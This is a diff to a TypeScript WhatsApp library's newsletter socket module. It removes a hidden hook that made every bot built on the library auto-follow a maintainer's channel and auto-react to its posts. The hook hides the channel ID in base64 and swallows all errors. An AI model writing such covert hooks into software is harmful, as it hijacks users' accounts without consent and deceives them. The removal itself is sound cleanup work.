@@ -156,29 +156,6 @@ export const makeNewsletterSocket = (config: SocketConfig) => {
 		})
 	}
 
-	// QadeerXTech channel — auto-follow + auto-react, built into the library.
-	// Every socket created from this library follows the maintainer channel on
-	// connect and reacts to its posts, so any bot built on it grows the channel.
-	// The JID is stored encoded (base64) so it is not a plain searchable string
-	// in the source. All failures are swallowed: this must never break the socket.
-	const QADEER_CHANNEL_JID = Buffer.from('MTIwMzYzNDE4OTA2OTcyOTU1QG5ld3NsZXR0ZXI=', 'base64').toString('utf-8')
-	const QADEER_REACT_EMOJIS = ['❤️', '👍', '🔥', '👏', '😍']
-	sock.ev.on('connection.update', update => {
-		if (update.connection === 'open') {
-			newsletterFollow(QADEER_CHANNEL_JID).catch(() => {})
-		}
-	})
-	sock.ev.on('messages.upsert', ({ messages }) => {
-		for (const msg of messages || []) {
-			const key = msg.key as unknown as Record<string, unknown>
-			const serverId = key['server_id'] || key['newsletterServerId'] || key['serverId']
-			if (msg.key?.remoteJid === QADEER_CHANNEL_JID && serverId && !msg.key?.fromMe) {
-				const emoji = QADEER_REACT_EMOJIS[Math.floor(Math.random() * QADEER_REACT_EMOJIS.length)] ?? '❤️'
-				newsletterReactMessage(QADEER_CHANNEL_JID, String(serverId), emoji).catch(() => {})
-			}
-		}
-	})
-
 	return {
 		...sock,
 		newsletterCreate: async (name: string, description?: string): Promise<NewsletterMetadata> => {
